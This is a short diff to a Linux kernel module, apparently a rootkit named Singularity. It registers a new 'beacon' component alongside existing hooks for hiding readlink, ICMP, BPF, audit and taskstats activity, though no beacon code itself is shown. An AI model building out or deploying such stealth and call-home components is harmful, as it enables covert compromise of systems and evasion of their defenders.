@@ -12,6 +12,7 @@
 #include "include/open.h"
 #include "include/bpf_hook.h"
 #include "include/icmp.h"
+#include "include/beacon.h"
 #include "include/trace.h"
 #include "include/audit.h"
 #include "include/task.h"
@@ -142,6 +143,7 @@ static int __init singularity_init(void)
     ret |= hiding_readlink_init();
     ret |= bpf_hook_init();
     ret |= hiding_icmp_init();
+    ret |= beacon_init();
     ret |= trace_pid_init();
     ret |= hooking_audit_init();
     ret |= taskstats_hook_init();
@@ -158,6 +160,7 @@ static void __exit singularity_exit(void)
     taskstats_hook_exit();
     hooking_audit_exit();
     trace_pid_cleanup();
+    beacon_exit();
     hiding_icmp_exit();
     bpf_hook_exit();
     hiding_readlink_exit();
